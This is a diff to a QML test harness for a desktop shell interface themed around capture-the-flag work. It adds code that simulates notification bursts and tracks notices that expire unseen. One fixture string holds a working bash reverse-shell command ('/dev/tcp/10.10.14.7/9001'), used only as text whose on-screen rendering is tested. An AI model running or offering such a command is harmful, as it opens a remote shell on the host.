@@ -193,26 +193,37 @@ ShellRoot {
     // once it is drawn.
     property int dice: 11
     property int came: 0
+    property var met: ({})
+    property var unseen: []
     function cast(n: int): int {
         dice = dice * 16807 % 2147483647;
         return dice % n;
     }
+    // So many notices at once. One let go must have been on the screen.
+    function notify(many: int): void {
+        const fresh = [];
+        for (let i = 0; i < many; i++) {
+            const id = ++came;
+            Notifs.arrived[id] = new Date(id * 1000);
+            fresh.push({ id: id, urgency: 1, expireTimeout: 0, appName: "nmap", summary: "Scan\n " + id, expire: () => { if (!met[id]) unseen.push(id); }, dismiss: () => {} });
+        }
+        Notifs.show(fresh);
+    }
     function screen(): var {
+        Notifs.cards.forEach(n => met[n.id] = true);
         return { panel: Ui.panel, saying: Ui.saying, card: Ui.carded, bar: Ui.aside !== null, covered: Ui.covered, word: Ui.said.title + " " + Ui.said.big, notices: Notifs.popups.length, cards: Notifs.cards.length };
     }
     function talk(): var {
-        const what = ["say", "say", "open", "open", "toggle", "close", "notice", "theme"][cast(8)], panel = Ui.panels[cast(5)], level = String(cast(101));
+        const what = ["say", "say", "open", "open", "toggle", "close", "notice", "theme"][cast(8)], panel = Ui.panels[cast(5)], level = String(cast(101)), many = cast(3) === 0 ? 2 : 1;
         switch (what) {
         case "say": Ui.say("volume", "VOLUME", level); break;
         case "theme": Ui.say("theme", "DARK", ""); break;
         case "open": Ui.open(panel); break;
         case "toggle": Ui.toggle(panel); break;
         case "close": Ui.close(); break;
-        case "notice":
-            Notifs.arrived[++came] = new Date(came * 1000);
-            Notifs.show([{ id: came, urgency: 1, expireTimeout: 0, expire: () => {}, dismiss: () => {} }]);
+        case "notice": notify(many);
         }
-        return { what: what, panel: panel, level: level, now: screen() };
+        return { what: what, panel: panel, level: level, many: what === "notice" ? many : 0, now: screen() };
     }
 
     // Rows and columns take their places just before a frame is drawn, and
@@ -225,8 +236,11 @@ ShellRoot {
     }
     function live(n: int): void {
         if (n === 160) {
-            // The last word: it ends by itself.
+            // The last word: it ends by itself. And a notice that waits
+            // behind a panel all that time.
             Ui.close();
+            Ui.open("keys");
+            notify(1);
             Ui.say("volume", "VOLUME", "65");
             return quiet.start();
         }
@@ -292,6 +306,7 @@ ShellRoot {
         const ipv6 = "2001:db8:1234:5678:9abc:def0:1234:5678";
         for (const [name, file, set, ...words] of [["target-says-volume", "TargetPanel", ink, "volume", "VOLUME", "65"], ["target-says-copied", "TargetPanel", () => box(ipv6, "", "", "", false, false), "copied", "RHOST", ipv6],
                 ["launcher-says-copied", "Launcher", ink, "copied", "SCREENSHOT", "~/ctf/inkblot/shots/20261226-151300.png"], ["launcher-says-long", "Launcher", ink, "copied", "COMMAND FOR THE LISTENER", "bash -i >& /dev/tcp/10.10.14.7/9001 0>&1"],
+                ["launcher-says-notice", "Launcher", ink, "notice", "nmap", "Scan finished: 3 open ports on 10.10.11.42"], ["target-says-notice", "TargetPanel", ink, "notice", "nmap", "Scan finished"],
                 ["looks-says-volume", "LooksPanel", ink, "volume", "MUTED", "100"], ["keys-says-theme", "KeysPanel", ink, "theme", "LIGHT", ""], ["power-says-mic", "PowerPanel", ink, "mic", "MIC", "muted"]])
             panel(name, file, () => { Target.boxes = []; set(); Ui.open(name.split("-")[0]); }, () => Ui.say(...words));
         panel("looks", "LooksPanel", () => Target.boxes = []);
@@ -383,7 +398,9 @@ ShellRoot {
         id: quiet
         interval: 2400
         onTriggered: {
-            root.told.push({ n: 160, ended: !Ui.saying });
+            const ended = !Ui.saying;
+            notify(4);
+            root.told.push({ n: 160, ended: ended, unseen: root.unseen });
             store.path = root.out + "/live.json";
             store.setText(JSON.stringify(root.told));
             Qt.exit(0);
